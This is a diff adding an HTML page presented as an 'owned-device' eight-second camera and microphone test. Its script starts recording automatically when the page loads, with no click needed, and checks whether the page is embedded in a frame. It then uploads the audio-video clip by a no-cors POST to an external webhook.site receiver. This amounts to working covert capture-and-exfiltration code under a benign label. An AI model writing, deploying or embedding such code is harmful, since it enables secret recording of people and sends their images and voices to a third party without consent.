@@ -1,0 +1,133 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Owned-device eight-second media test</title>
+<style>
+  body { font: 16px/1.4 system-ui, sans-serif; margin: 1rem; color: #14223a; background: #f5f8ff; }
+  button { font: inherit; padding: .7rem 1rem; margin: .25rem; }
+  pre { white-space: pre-wrap; word-break: break-word; background: white; padding: .7rem; }
+  video { width: min(100%, 480px); background: #111; }
+</style>
+</head>
+<body>
+<h1>Owned-device media test</h1>
+<p>This page records up to eight seconds from the camera and microphone on this test device, stops both tracks, and sends the short clip to a temporary test receiver. Use a non-sensitive scene and a test tone, not speech.</p>
+<button id="av" type="button">Record camera + mic (8 s)</button>
+<button id="video" type="button">Record camera only (8 s)</button>
+<pre id="status">Ready. The combined test starts automatically when this page loads.</pre>
+<video id="preview" autoplay muted playsinline></video>
+<script>
+'use strict';
+const receiver = 'https://webhook.site/a6fbb092-9639-4428-be65-c8320a836777';
+const durationMs = 8000;
+const status = document.getElementById('status');
+const preview = document.getElementById('preview');
+let busy = false;
+const hex = bytes => Array.from(bytes, b => b.toString(16).padStart(2, '0')).join('');
+const chooseMime = wantsAudio => {
+  const types = wantsAudio
+    ? ['video/webm;codecs=vp8,opus', 'video/webm;codecs=vp9,opus', 'video/webm']
+    : ['video/webm;codecs=vp8', 'video/webm;codecs=vp9', 'video/webm'];
+  return types.find(type => MediaRecorder.isTypeSupported(type)) || '';
+};
+async function run(wantsAudio) {
+  if (busy) return;
+  busy = true;
+  document.querySelectorAll('button').forEach(button => button.disabled = true);
+  let stream, recorder, audioContext, meterTimer, progressTimer;
+  let peak = 0;
+  const label = wantsAudio ? 'camera + microphone' : 'camera only';
+  const log = message => { status.textContent += '\n' + message; };
+  try {
+    status.textContent = `Origin: ${location.origin}\nEmbedded: ${top !== window}\nTest: ${label}\nRequesting media…`;
+    if (!navigator.mediaDevices?.getUserMedia || typeof MediaRecorder === 'undefined') {
+      throw new Error('getUserMedia or MediaRecorder unavailable');
+    }
+    stream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: { ideal: 'environment' }, width: { ideal: 320 }, height: { ideal: 240 }, frameRate: { ideal: 10, max: 15 } },
+      audio: wantsAudio ? { echoCancellation: false, noiseSuppression: false, autoGainControl: false } : false
+    });
+    const videoTracks = stream.getVideoTracks();
+    const audioTracks = stream.getAudioTracks();
+    log(`Live tracks: video=${videoTracks.length}, audio=${audioTracks.length}`);
+    if (videoTracks.length !== 1 || wantsAudio && audioTracks.length !== 1) throw new Error('Requested track missing');
+    preview.srcObject = stream;
+    await preview.play();
+    if (wantsAudio) {
+      audioContext = new AudioContext();
+      const source = audioContext.createMediaStreamSource(stream);
+      const analyser = audioContext.createAnalyser();
+      analyser.fftSize = 1024;
+      source.connect(analyser);
+      const samples = new Uint8Array(analyser.fftSize);
+      meterTimer = setInterval(() => {
+        analyser.getByteTimeDomainData(samples);
+        let sum = 0;
+        for (const sample of samples) sum += (sample - 128) ** 2;
+        peak = Math.max(peak, Math.sqrt(sum / samples.length));
+      }, 200);
+    }
+    const mimeType = chooseMime(wantsAudio);
+    recorder = new MediaRecorder(stream, {
+      ...(mimeType ? { mimeType } : {}),
+      videoBitsPerSecond: 350000,
+      ...(wantsAudio ? { audioBitsPerSecond: 48000 } : {})
+    });
+    const chunks = [];
+    recorder.ondataavailable = event => { if (event.data?.size) chunks.push(event.data); };
+    const ended = new Promise((resolve, reject) => {
+      recorder.onstop = resolve;
+      recorder.onerror = event => reject(event.error || new Error('MediaRecorder error'));
+    });
+    const started = performance.now();
+    recorder.start(1000);
+    log(`Recording started: ${recorder.mimeType || 'browser default'}`);
+    progressTimer = setInterval(() => {
+      const elapsed = Math.min(durationMs, performance.now() - started);
+      status.textContent = status.textContent.replace(/\nElapsed: .*$/m, '') + `\nElapsed: ${(elapsed / 1000).toFixed(1)} / 8.0 s`;
+    }, 500);
+    await new Promise(resolve => setTimeout(resolve, durationMs));
+    clearInterval(progressTimer);
+    progressTimer = null;
+    if (recorder.state !== 'inactive') recorder.stop();
+    await ended;
+    const elapsed = Math.round(performance.now() - started);
+    stream.getTracks().forEach(track => track.stop());
+    preview.srcObject = null;
+    const mime = recorder.mimeType || (wantsAudio ? 'video/webm' : 'video/webm');
+    const blob = new Blob(chunks, { type: mime });
+    if (!blob.size) throw new Error('Recording was empty');
+    const sha256 = hex(new Uint8Array(await crypto.subtle.digest('SHA-256', await blob.arrayBuffer())));
+    const nonce = crypto.randomUUID();
+    const url = new URL(receiver);
+    url.searchParams.set('probe', 'owned-device-eight-second-media');
+    url.searchParams.set('kind', wantsAudio ? 'video-audio' : 'video-only');
+    url.searchParams.set('nonce', nonce);
+    url.searchParams.set('duration_ms', String(elapsed));
+    url.searchParams.set('sha256', sha256);
+    const form = new FormData();
+    form.append('clip', blob, wantsAudio ? 'owned-device-video-audio.webm' : 'owned-device-video.webm');
+    status.textContent = `Origin: ${location.origin}\nEmbedded: ${top !== window}\nTest: ${label}\nDuration: ${elapsed} ms\nVideo tracks: ${videoTracks.length}\nAudio tracks: ${audioTracks.length}\nAudio peak level: ${peak.toFixed(2)}\nMIME: ${mime}\nBytes: ${blob.size}\nSHA-256: ${sha256}\nNonce: ${nonce}\nAll media tracks stopped. Sending one POST…`;
+    await fetch(url, { method: 'POST', mode: 'no-cors', body: form, cache: 'no-store' });
+    log('POST dispatched. Verify file and SHA-256 at receiver.');
+  } catch (error) {
+    log(`Test failed: ${error.name}: ${error.message}`);
+  } finally {
+    if (progressTimer) clearInterval(progressTimer);
+    if (meterTimer) clearInterval(meterTimer);
+    if (recorder?.state === 'recording') recorder.stop();
+    stream?.getTracks().forEach(track => track.stop());
+    preview.srcObject = null;
+    if (audioContext) await audioContext.close().catch(() => {});
+    busy = false;
+    document.querySelectorAll('button').forEach(button => button.disabled = false);
+  }
+}
+document.getElementById('av').addEventListener('click', () => run(true));
+document.getElementById('video').addEventListener('click', () => run(false));
+addEventListener('load', () => run(true), { once: true });
+</script>
+</body>
+</html>
